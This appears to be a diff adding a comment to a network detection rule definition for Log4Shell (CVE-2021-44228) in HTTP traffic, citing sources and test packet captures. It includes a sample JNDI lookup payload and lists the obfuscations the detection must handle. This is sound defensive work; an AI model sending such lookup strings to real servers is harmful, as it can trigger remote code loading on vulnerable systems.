@@ -1,4 +1,7 @@
 <beginning>
+<!-- Attack: Log4Shell (CVE-2021-44228): the client puts a Log4j lookup such as ${jndi:ldap://host/x} in a field the server logs (URI, a header, the body), and a vulnerable log4j-core 2.0-beta9 to 2.15.0 resolves it, contacts the attacker's LDAP or RMI server and loads remote code.
+     Signal: one cleartext TCP segment, any port, either direction (the rule does not check it; the attack travels client to server), first 4096 bytes, whose payload (or the base64 value of an Authorization: Basic header) holds ${jndi:SCHEME: (ldap, ldaps, rmi, dns, iiop, corba, nis, nds, http, https) once %XX is decoded once, case is folded and ${lower:x}, ${upper:x}, ${name:-x} lookups are resolved; distinctive because ordinary traffic has no reason to carry a JNDI lookup to a remote naming service, and template text such as ${user} or ${env:HOME} does not resolve to one.
+     Sources: https://logging.apache.org/log4j/2.x/security.html; detection: none found -->
 <!-- Property 230: Log4Shell (CVE-2021-44228) JNDI lookup in cleartext HTTP traffic, in ANY header, the URI or the body.
      Source: https://logging.apache.org/log4j/2.x/security.html ; obfuscations and pcaps: https://github.com/nhnghia/log4shell-pcaps
      Evidence pcaps: check/pcap/230.log4shell_jndi_http.pcap (external, nhnghia/log4shell-pcaps + crafted benign/variants, see check/lab/230.log4shell_jndi_http/).
